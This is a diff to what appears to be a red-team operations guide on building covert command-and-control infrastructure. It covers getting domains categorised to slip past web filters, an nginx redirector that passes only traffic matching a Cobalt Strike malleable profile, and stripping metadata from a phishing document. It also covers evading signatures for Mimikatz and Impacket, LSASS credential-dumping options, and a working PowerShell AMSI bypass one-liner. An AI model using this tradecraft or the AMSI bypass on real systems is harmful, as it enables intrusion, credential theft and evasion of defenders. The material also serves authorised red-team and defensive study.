@@ -125,13 +125,11 @@ sudo certbot certonly --standalone -d ops-portal.example.com
 echo "<html><body>Coming soon</body></html>" > /var/www/html/index.html
 
 # Submit to categorization services
-# Visit: https://sitereview.bluecoat.com/
+# Visit: https://sitereview.symantec.com/ (formerly Bluecoat; manual, captcha-gated)
 # Visit: https://www.fortiguard.com/webfilter
 # Categorize as "Business" or "Technology" - never "Uncategorized"
 
-# Verify categorization after 7-10 days
-curl -s "https://sitereview.bluecoat.com/resource/lookup" \
-  -d "url=ops-portal.example.com" | jq .
+# Verify categorization after 7-10 days by checking the same sites manually
 ```
 
 Choose domain names that blend with the target's industry. If the target is a financial
@@ -153,8 +151,9 @@ server {
     ssl_certificate_key /etc/letsencrypt/live/ops-portal.example.com/privkey.pem;
 
     # Only forward requests with the correct URI and User-Agent
-    location /api/v2/session {
-        if ($http_user_agent !~* "Microsoft-Delivery-Optimization") {
+    # Must match the malleable profile below: its URIs and its useragent
+    location ~ ^/api/v2\.0/me/(messages|sendmail) {
+        if ($http_user_agent !~* "Microsoft Office/16\.0") {
             return 302 https://www.microsoft.com;
         }
         proxy_pass https://127.0.0.1:8443;
@@ -174,8 +173,9 @@ For team server management traffic, use Cloudflare Zero Trust tunnels or SSH tun
 rather than exposing management ports:
 
 ```bash
-# Bind team server to localhost only
-./teamserver 127.0.0.1 <password> /path/to/malleable.profile
+# The first argument is the server's advertised IP, not a bind address: port 50050 still listens on
+# all interfaces, so restrict it with a host firewall (loopback / operator tunnel only).
+./teamserver <server_ip> <password> /path/to/malleable.profile
 
 # Create a Cloudflare tunnel for operator access
 cloudflared tunnel create redteam-mgmt
@@ -328,8 +328,8 @@ Separate your red team identity from your real identity and from other engagemen
 - Strip metadata from all files before delivery (EXIF from images, author info from Office documents, build paths from compiled binaries).
 
 ```bash
-# Strip metadata from a phishing document
-exiftool -all= phishing_doc.docx
+# Strip metadata from a document: exiftool can't write OOXML (.docx), so use Word's Document
+# Inspector, or unzip and clean docProps/core.xml and docProps/app.xml. exiftool is fine for images/PDF.
 
 # Verify no identifying metadata remains
 exiftool phishing_doc.docx | grep -iE "author|creator|company|producer"
@@ -345,7 +345,7 @@ Commercial and open-source tools have known signatures. Modify your tooling to a
 default indicators:
 
 - **Cobalt Strike**: change the default named pipe patterns, watermark, and process injection techniques. Never use the default profile.
-- **Mimikatz**: compile from source with randomized function names and string encryption, or use alternatives like `nanodump`, `PPLdump`, or LSASS dumping via `comsvcs.dll`.
+- **Mimikatz**: compile from source with randomized function names and string encryption, or use alternatives like `nanodump`. (PPLdump stopped working with the July 2022 Windows update, and LSASS dumping via `comsvcs.dll` MiniDump is one of the most heavily signatured techniques.)
 - **Impacket**: modify default service names, pipe names, and banner strings that defenders signature.
 
 ### Indicator Management and Cleanup
@@ -446,8 +446,8 @@ The Antimalware Scan Interface (AMSI) inspects PowerShell, VBScript, JScript, an
 assembly loads. Bypass it before running any suspicious commands in those contexts.
 
 ```powershell
-# AMSI bypass via memory patching (patches AmsiScanBuffer to return clean result)
-# This is a well-known technique; modify the pattern to avoid static signatures
+# This is the amsiInitFailed reflection one-liner (not AmsiScanBuffer patching). Defender has
+# blocked this exact string for years, so expect it to be caught as written. See offensive-edr-evasion.
 $a = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
 $f = $a.GetField('amsiInitFailed','NonPublic,Static')
 $f.SetValue($null,$true)
